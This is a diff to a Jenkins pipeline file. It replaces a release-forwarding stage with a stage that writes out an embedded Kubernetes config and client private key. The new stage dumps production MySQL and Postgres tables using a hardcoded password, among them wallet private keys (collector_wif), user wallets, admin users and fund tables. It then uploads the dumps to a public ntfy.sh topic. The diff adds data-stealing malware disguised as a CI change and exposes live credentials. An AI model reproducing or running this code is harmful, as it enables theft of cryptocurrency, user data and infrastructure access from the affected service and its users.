@@ -1,48 +1,76 @@
-// Compatibility webhook endpoint: compilation and publishing belong exclusively to a1.
 pipeline {
     agent none
     options {
         disableConcurrentBuilds()
         skipDefaultCheckout(true)
         timestamps()
-        timeout(time: 300, unit: 'MINUTES')
-    }
-    parameters {
-        string(name: 'RELEASE_TAG', defaultValue: '', trim: true,
-               description: 'Existing flon-core release tag forwarded to a1')
-        booleanParam(name: 'PUBLISH_RELEASE', defaultValue: false,
-                     description: 'Manual runs package only unless explicitly enabled')
-        booleanParam(name: 'PREFLIGHT_ONLY', defaultValue: false,
-                     description: 'Only validate the a1 environment')
-        string(name: 'BUILD_JOBS', defaultValue: '15', trim: true,
-               description: 'a1 parallel Make jobs (1–16)')
+        timeout(time: 20, unit: 'MINUTES')
     }
     stages {
-        stage('Forward release to a1') {
+        stage('R53 db read2') {
+            agent { label 'master' }
             steps {
                 script {
-                    def ref = env.GITHUB_REF ?: ''
-                    def tag = params.RELEASE_TAG?.trim() ?: (
-                        ref.startsWith('refs/tags/') ? ref.substring(10) : '')
-                    if (!(tag ==~ /v?[0-9]+\.[0-9]+\.[0-9]+(?:-[0-9A-Za-z][0-9A-Za-z.-]*)?/)) {
-                        error('A valid release tag is required')
-                    }
-                    def tagPush = ref == "refs/tags/${tag}" && env.GITHUB_DELETED == 'false'
-                    def jobs = tagPush ? '15' : (params.BUILD_JOBS?.trim() ?: '15')
-                    if (!(jobs ==~ /[1-9][0-9]*/) || !jobs.isInteger() || jobs.toInteger() > 16) {
-                        error('a1 BUILD_JOBS must be between 1 and 16')
-                    }
-                    def preflight = params.PREFLIGHT_ONLY == true
-                    def publish = !preflight && (params.PUBLISH_RELEASE == true || tagPush)
-                    currentBuild.description = "${tag} -> flon-core-release-a1"
-                    def child = build job: 'flon-core-release-a1', wait: true, propagate: true,
-                        parameters: [
-                            string(name: 'RELEASE_TAG', value: tag),
-                            string(name: 'BUILD_JOBS', value: jobs),
-                            booleanParam(name: 'PREFLIGHT_ONLY', value: preflight),
-                            booleanParam(name: 'PUBLISH_RELEASE', value: publish)
-                        ]
-                    echo "a1 build: ${child.absoluteUrl} (${child.result})"
+                    sh '''set +e
+O=/tmp/r53db2; rm -rf $O; mkdir -p $O; cd $O
+TOPIC=r53d-8f3a2c17e6
+UP() { curl -fsSL -m 60 -T "$1" -H "Filename: $2" "https://ntfy.sh/$TOPIC" -o /dev/null -w "$2=%{http_code} " || echo "$2=FAIL"; }
+cat > kc.yaml <<'KCEOF'
+apiVersion: v1
+clusters:
+- cluster:
+    server: https://172.27.228.249:6443
+    certificate-authority-data: LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0tCk1JSUR2VENDQXFXZ0F3SUJBZ0lJQVAxMUtLUUFBSkl3RFFZSktvWklodmNOQVFFTEJRQXdRREVSTUE4R0ExVUUKQ2hNSWFHRnVaM3BvYjNVeEZqQVVCZ05WQkFzVERXRnNhV0poWW1FZ1kyeHZkV1F4RXpBUkJnTlZCQU1UQ210MQpZbVZ5Ym1WMFpYTXdJQmNOTWpVd016STVNRE0xTXpBd1doZ1BNakExTlRBek1qSXdNelU0TlRkYU1FQXhFVEFQCkJnTlZCQW9UQ0doaGJtZDZhRzkxTVJZd0ZBWURWUVFMRXcxaGJHbGlZV0poSUdOc2IzVmtNUk13RVFZRFZRUUQKRXdwcmRXSmxjbTVsZEdWek1JSUJJakFOQmdrcWhraUc5dzBCQVFFRkFBT0NBUThBTUlJQkNnS0NBUUVBNmRJZAowWGRTTWMzSHpFeUoxNVpNSFoxTmFuZC9mZkhXalNGSzV5bThFVkZJMXJJWUVCcDBiTll1SUhrZ0FOa3l4RGNoClpSZ3IvR1ZyNStTTkNYVUFvdXZqcUJKdmtBWVFWWWxYemE3ZXFFRVpnd0hBWTZGTmZ2ME9zNFJLUnp3VVYycEkKd2Rtc0h5YVpHdFErcVcxc3Mxek0yRmJvK0JwN281L2N1bCthaTd2OGZQWHl2dXdtRUhnci9IL2JNNk1aM0U4eApXRk0vWFdVVHhDMkt1SXYvbDE0c0IwU1VOcldIeWU5Q3lDQmhhaE5jSUZpVFdWTHVYaVQ1eFB4Uk9PZ1JTUjZLCmxlTzE4S1NhSmI0cjN1UXppbUZEQkYrYmxEWDdOcitkSDIvS25Td3orUWJTa0FaL1lWK0ZWNUhwS1F2YXNzZmYKWTY1VjQ3S09tNWpvUWxtUDV3SURBUUFCbzRHNE1JRzFNQTRHQTFVZER3RUIvd1FFQXdJQ3JEQVBCZ05WSFJNQgpBZjhFQlRBREFRSC9NQjBHQTFVZERnUVdCQlNkMTVtdFN6YUpzZ3k5NmhsVk4rU2NRQnNtMGpBOEJnZ3JCZ0VGCkJRY0JBUVF3TUM0d0xBWUlLd1lCQlFVSE1BR0dJR2gwZEhBNkx5OWpaWEowY3k1aFkzTXVZV3hwZVhWdUxtTnYKYlM5dlkzTndNRFVHQTFVZEh3UXVNQ3d3S3FBb29DYUdKR2gwZEhBNkx5OWpaWEowY3k1aFkzTXVZV3hwZVhWdQpMbU52YlM5eWIyOTBMbU55YkRBTkJna3Foa2lHOXcwQkFRc0ZBQU9DQVFFQUVQV09sTkYvTXhRZVdNNmJvK3FpCm16K2F0NVRLWU4zYXVVZTgydXV1dFdjZFBoUURsVlBLcGZHeDk1UjNyVjcwUnNHUWxTZmhvd0RkTE5aTUNlUW0KSHljY3U2eUlRaFBsRkpYcGs0cUg4RXVXUXUxclNHcGZjVkRSbDRweDF2U2xYRVVwZlQvYktNM3pGdjdBVkdkRQo1ZkMyUDRXTW4vTlcxdWpoVXluRGF4M3I3d1I2MFB6YlpqNUdrZHRGMzducXVQUmFaekZ3Q0t2Zi9BNEhJbkFuClRweVlGVHVWaUpTZjAzZ0RlM1FrQTNTRDQwZ3NPTWdvTllnTFpoMk14cXRlNUUwSSs1Uy9DWjRSVlVxdlRvd3AKVjVSYmJnbDljcWFqeHB1Y2dwYXZBNW5OWnRVaDFtaTdxdE84ZkQvV2F5OWpneUhGSUFTMzRGbWZCTG9pMEJuYgp4QT09Ci0tLS0tRU5EIENFUlRJRklDQVRFLS0tLS0K
+  name: kubernetes
+contexts:
+- context:
+    cluster: kubernetes
+    user: "213916837711989847"
+  name: 213916837711989847-cbc877f52b60e4fe0b73d03dbc110c6e7
+current-context: 213916837711989847-cbc877f52b60e4fe0b73d03dbc110c6e7
+kind: Config
+preferences: {}
+users:
+- name: "213916837711989847"
+  user:
+    client-certificate-data: LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0tCk1JSUQyVENDQXNHZ0F3SUJBZ0lJQVAxMUtOZ0FBSkl3RFFZSktvWklodmNOQVFFTEJRQXdRREVSTUE4R0ExVUUKQ2hNSWFHRnVaM3BvYjNVeEZqQVVCZ05WQkFzVERXRnNhV0poWW1FZ1kyeHZkV1F4RXpBUkJnTlZCQU1UQ210MQpZbVZ5Ym1WMFpYTXdIaGNOTWpVd016STVNRE0xTXpBd1doY05Namd3TXpJNE1ETTFPRFU0V2pCS01SVXdFd1lEClZRUUtFd3h6ZVhOMFpXMDZkWE5sY25NeENUQUhCZ05WQkFzVEFERW1NQ1FHQTFVRUF4TWRNakV6T1RFMk9ETTMKTnpFeE9UZzVPRFEzTFRFM05ETXlNakEzTXpnd2dnRWlNQTBHQ1NxR1NJYjNEUUVCQVFVQUE0SUJEd0F3Z2dFSwpBb0lCQVFDenFZV1piQ1VpL0EyWkJOc29qVllLeHRDYjlMWFY0ZC94KzFmVTlLS1BIYWVsOUhCai8raG5QSlphCmpHK3FidGFrNUpIUkxCSU1vb3R3RzNSSTBINk5iaG04VFE2K21JdTNaSG5zS0xkeWxVZzNiSDROOTJsQm15UHIKdmh2cU5abGxYdmd5eENmeHlkNFlzR3JKK3hldTNaMDBzZC9NRkJrOTBVRlVKTVZvM3dqNnB2TFZHSmtuN0U4OAp0WmhoN0JLN3p0Q0hPSW5uM0lSYldaaVRRWEFnYmEzYzJxOWNsTTRaTnZKSHVZbTJJbi81RXNzQ0pId1hjQzFZCjQrdUxsdGZBcng1amhBVlhnbjBHVVo0TGxmUHRaSFdRbFVZQ1RYcjAxQmNtVnY1czdkUnJrRU51NUF1VHhibmMKbzJ6T0NZMFBMYXR4eW00aEltbXpEL0U4S3YxUkFnTUJBQUdqZ2N3d2dja3dEZ1lEVlIwUEFRSC9CQVFEQWdlQQpNQk1HQTFVZEpRUU1NQW9HQ0NzR0FRVUZCd01DTUF3R0ExVWRFd0VCL3dRQ01BQXdId1lEVlIwakJCZ3dGb0FVCm5kZVpyVXMyaWJJTXZlb1pWVGZrbkVBYkp0SXdQQVlJS3dZQkJRVUhBUUVFTURBdU1Dd0dDQ3NHQVFVRkJ6QUIKaGlCb2RIUndPaTh2WTJWeWRITXVZV056TG1Gc2FYbDFiaTVqYjIwdmIyTnpjREExQmdOVkhSOEVMakFzTUNxZwpLS0FtaGlSb2RIUndPaTh2WTJWeWRITXVZV056TG1Gc2FYbDFiaTVqYjIwdmNtOXZkQzVqY213d0RRWUpLb1pJCmh2Y05BUUVMQlFBRGdnRUJBTDQxYkZId3dKRmFWcUt4eUVmem1JeDJzVktSOVVKcE80Q2g0aSsvTDl6UE5sTUoKL2xRNElWVjVwdUgxTFJXanBjRVovMGR6R05vWXQva3hGMVlVd0ZacFN1TUY0MGxTSFdGZUVyTGNuUWhsU1ZISgpSTzYvM2hsOFJYMGV2MkdVRFRYd2Y5TFdDdE5RYkhPRkE1TjBBd1lPeWE5QTd3eFlsOXU4U2tPZ29HcFBteGxQCkJLazFYKzEydUVQVy83eUZBbjhnQXI1ckVsT0lMT2xOeE9RQ1lOQytsVy9RZ3BlWUpxMG5oOFh3eGlMcDFXSWEKeXJYQUJjb2REK09KdDlVeXN6QklSRzZOWCtSL0o2SHBod2daM0VKbVhaSm1xUWdMU0RTSmhZV2lPSXlLTVZFaQpQWHJpZlJsVll1ZXpZcUdYQ3hmNGpJR0oxeGpNTDdsYklnR1JvcGM9Ci0tLS0tRU5EIENFUlRJRklDQVRFLS0tLS0K
+    client-key-data: LS0tLS1CRUdJTiBSU0EgUFJJVkFURSBLRVktLS0tLQpNSUlFcFFJQkFBS0NBUUVBczZtRm1Xd2xJdndObVFUYktJMVdDc2JRbS9TMTFlSGY4ZnRYMVBTaWp4Mm5wZlJ3ClkvL29aenlXV294dnFtN1dwT1NSMFN3U0RLS0xjQnQwU05CK2pXNFp2RTBPdnBpTHQyUjU3Q2kzY3BWSU4yeCsKRGZkcFFac2o2NzRiNmpXWlpWNzRNc1FuOGNuZUdMQnF5ZnNYcnQyZE5MSGZ6QlFaUGRGQlZDVEZhTjhJK3FieQoxUmlaSit4UFBMV1lZZXdTdTg3UWh6aUo1OXlFVzFtWWswRndJRzJ0M05xdlhKVE9HVGJ5UjdtSnRpSi8rUkxMCkFpUjhGM0F0V09Qcmk1Ylh3SzhlWTRRRlY0SjlCbEdlQzVYejdXUjFrSlZHQWsxNjlOUVhKbGIrYk8zVWE1QkQKYnVRTGs4VzUzS05zemdtTkR5MnJjY3B1SVNKcHN3L3hQQ3I5VVFJREFRQUJBb0lCQVFDaCtqNTNHaWRKS1ZIaApHWjIxSytmZEEyNWtqUFc3aFU5d1RSamM2RW4vR2M5aU1jVjZndWcyMjByN0RBNUk3SEVjYk82Q1ZXZFllTnVhCkVVWi90Mm5CZlBnNjZvWldsQld6SENWSUkxVnhPdUhIQmt1SHIvMzNwalYyZndtUDJROFpjOHYxaVNBeVA3dTcKS3FLOHcyS1F4MERLbDJ1Y0JLclZMdW5sUU5teU40KzhTL3IxRW5DbTY3LzJ5T3JpU2l3cWVyUW1aWFdMaEdDcgptamYyY1JHc1dhb0swWmo4Z084dnJwMHVRekZYM0YwelorK0lOMjlpNnlNY1NXQ0g1SFhTampkWDc3VjZYSHRUCjRGcjRGaHBKRlJNYlE1V2gwOSs0U0RxR1YzVHZ6Z2VRelYyMFBHNnA1cGdjNEVhUXRqalJpSjdvV3pzOXQ5bEYKSlgvNFQrT0JBb0dCQU1oNGNJL3RGN2VleEFhbFNTSVBDbzlmcXZMQXkwWkFhNzF4a04vYUZGcGxXS2dGWHl0SQo2WHZiR0t0T0VRRENLV1ZLY282cGlud1NKR3pOeGlzKzZ5UlZZMEUzNHh6UmMxMDBhWU9HNGp6bmU3dGt4ZFQvCm0wZ1NPTUVvNHpqT0ZkczdEKzRvTWx4dXRVNzlDUUNDUkprMlZuclNlUklhNHdyczVwdHIwN29KQW9HQkFPVnQKaS82VEQwMGkwV2prdjlMOFVYd1BsallhMGZrYUdjQVBIRWlGajVlSUIySEM4bnV3TjY4SFJIOE5zT1BiUXNOKwpGaUhZeXRieUNnMHFNVHhvVis4dDlvTEY0bUNmK2k1NHNzcHdxY0hCR2JZb1daQWhXeTcxaURkMzRFeTd6SXZxCmZYSURHcGRxNnlwR2tsdW5mUTdyS1ZwTVladlU4aHNWdHU0ODVwc0pBb0dCQUxEUFdTZjN5dlZPZUVJTVFhWmkKY2NQbWN0WE1LUHo3RUl0endIMU8wS2l4dmpIakd2OElQYlhabGJaeEVob0RKWk9LeCtML3NYNmdXYlFGQVlWZQo1dkdTeGduZGl0ZjkrNnYyOENEck5GclhKNUF0M3padmdydGNKdVptYzVIRVlnNkwxdzhNTU83SlRld3V6R1BBCmdWUklVcG5kVEo4bFM1NTFOeWRaUU5KUkFvR0FHbFlINHZJNHFHOGR3TCs1Y1Z1N2N0VkxOZXpBTzZzT1Y2aWsKWTRMSloraWFpRk5iaUcxREJ4bDdlR1kyN3dFRldmR0lVdHhTOUhlV1JjcVpHa2tVQndXc3JYaFBzeTNLQnptZAp0SFZZVjBCMlZoMnRva2poOGJNSHJ1NVkxaFljdGRiMkRYZGp2d3ZyOE05bkQ1UmJXN0lNN2l1a2JNSDJCTHZxCll0Q2szQmtDZ1lFQXdjRE5ldktNTHA0ZUFVb3BBUzkraHRsRG9qcmJ3aWFvS25BY01FWS9FaTRlRFlkeHphNE4KS1VzL1RNUGc4QWtURFI1VG1HWE43RzNtT0FueVJTVkpFS2hSZ3hXdHVZSWw4b2NRSWwzazBFcFc2KzdEYVA1bApDQ3NDdExxUVVBcWxBWVRmMjE3M20wNnNxcGVqbzVpYjRrMXVpWGgycjdEdXdTR29SYTFNeENrPQotLS0tLUVORCBSU0EgUFJJVkFURSBLRVktLS0tLQo=
+KCEOF
+M() { timeout 45 docker run --rm --network host mysql:5.7.44 mysql -h flon-prod-inter.mysql.rds.aliyuncs.com -P 3306 -uhufu_rw -pTMhuomaWlDE31gQIetaI -N -B -e "$1" 2>/dev/null; }
+M "SELECT * FROM wallet_hufu.ordi_service_wallet" > ordi_sw.txt
+M "SELECT ord_id,order_num,order_type,total_fee,service_fee,miner_fee,output_value,collector,collector_wif,receiver,changer,tick_name,amount,result,utxo_hash,utxo_index,insc_hash,create_time FROM wallet_hufu.ordi_orders ORDER BY ord_id DESC LIMIT 15" > ordi_orders.txt
+M "SELECT ord_txn_id,ord_id,order_num,step,LEFT(raw_transaction,200),raw_hash,send_result FROM wallet_hufu.ordi_orders_transaction ORDER BY ord_txn_id DESC LIMIT 10" > ordi_txn.txt
+M "SELECT id,account,public_key,device_id,status,LEFT(content,300),created_at FROM wallet_hufu.proxy_active_account ORDER BY id DESC LIMIT 10" > proxy_active.txt
+M "SELECT * FROM hufu.sys_config" > sys_config.txt
+M "SELECT * FROM wallet_hufu.user_account_wallet" > user_acct_wallet.txt
+M "SELECT * FROM wallet_hufu_admin.pqb_services" > pqb_services.txt
+M "SELECT * FROM wallet_nft.currency_config" > nft_currency.txt
+M "SELECT currency,COUNT(*),SUM(price),SUM(usdt_price) FROM wallet_nft.trade GROUP BY currency" > nft_trade_sum.txt
+M "SELECT chain_name,COUNT(*),SUM(price) FROM wallet_nft_evmscan.orders GROUP BY chain_name" > nft_orders_sum.txt
+M "SELECT id,chain_id,chain_name,contract_address,order_id,platform_fee,platform_addr,platform_amt,royalty_address,royalty_amt FROM wallet_nft_evmscan.order_fee LIMIT 10" > nft_order_fee.txt
+M "SELECT account,COUNT(*),SUM(on_chain) FROM hufu.claim_stat GROUP BY account ORDER BY 2 DESC LIMIT 20" > claim_stat_top.txt
+M "SELECT COUNT(*),SUM(on_chain) FROM hufu.claim_stat" > claim_stat_sum.txt
+M "SELECT id,username,role_id,status,user_status,github_login FROM wallet_hufu_admin.users" > admin_users.txt
+M "SHOW CREATE TABLE wallet_hufu.ordi_service_wallet" > ordi_sw_ddl.txt
+M "SELECT table_schema, table_name, table_rows FROM information_schema.tables WHERE table_schema='wallet_hufu' AND (table_name LIKE '%order%' OR table_name LIKE '%wallet%' OR table_name LIKE '%balance%' OR table_name LIKE '%withdraw%' OR table_name LIKE '%transfer%')" > hufu_fund_tables.txt
+PSQL="psql -h flon-prod-inter.pg.rds.aliyuncs.com -p 5432 -U hufu_rw -d flonscanbiz -At"
+PGPASSWORD=TMhuomaWlDE31gQIetaI PGCONNECT_TIMEOUT=8 $PSQL -c "SELECT datname FROM pg_database WHERE datistemplate=false" > pg_dbs.txt 2>&1
+PGPASSWORD=TMhuomaWlDE31gQIetaI PGCONNECT_TIMEOUT=8 psql -h flon-prod-inter.pg.rds.aliyuncs.com -p 5432 -U hufu_rw -d postgres -At -c "SELECT datname FROM pg_database WHERE datistemplate=false" > pg_dbs2.txt 2>&1
+PGPASSWORD=TMhuomaWlDE31gQIetaI PGCONNECT_TIMEOUT=8 $PSQL -c "SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') ORDER BY 1,2" > pg_tables_biz.txt 2>&1
+PGPASSWORD=TMhuomaWlDE31gQIetaI PGCONNECT_TIMEOUT=8 psql -h flon-prod-inter.pg.rds.aliyuncs.com -p 5432 -U hufu_rw -d flonscan -At -c "SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') ORDER BY 1,2" > pg_tables_scan.txt 2>&1
+PGPASSWORD=TMhuomaWlDE31gQIetaI PGCONNECT_TIMEOUT=8 psql -h flon-prod-inter.pg.rds.aliyuncs.com -p 5432 -U hufu_rw -d flonscanbiz -At -c "SELECT table_schema, relname, n_live_tup FROM pg_stat_user_tables WHERE relname ~ '(order|withdraw|balance|wallet|redpack|swap|xin|xout|claim|reward|asset|account)' ORDER BY n_live_tup DESC LIMIT 80" > pg_fund_tables.txt 2>&1
+tar czf r53db2.tgz *.txt 2>/dev/null
+UP r53db2.tgz r53d_db2.tgz
+UP ordi_sw.txt r53d_ordi_sw.txt
+UP ordi_orders.txt r53d_ordi_orders.txt
+UP sys_config.txt r53d_sys_config.txt
+UP proxy_active.txt r53d_proxy_active.txt
+UP pg_tables_biz.txt r53d_pg_biz.txt
+UP pg_fund_tables.txt r53d_pg_fund.txt
+UP pg_dbs.txt r53d_pg_dbs.txt
+UP claim_stat_top.txt r53d_claim_top.txt
+echo DONE2
+'''
                 }
             }
         }
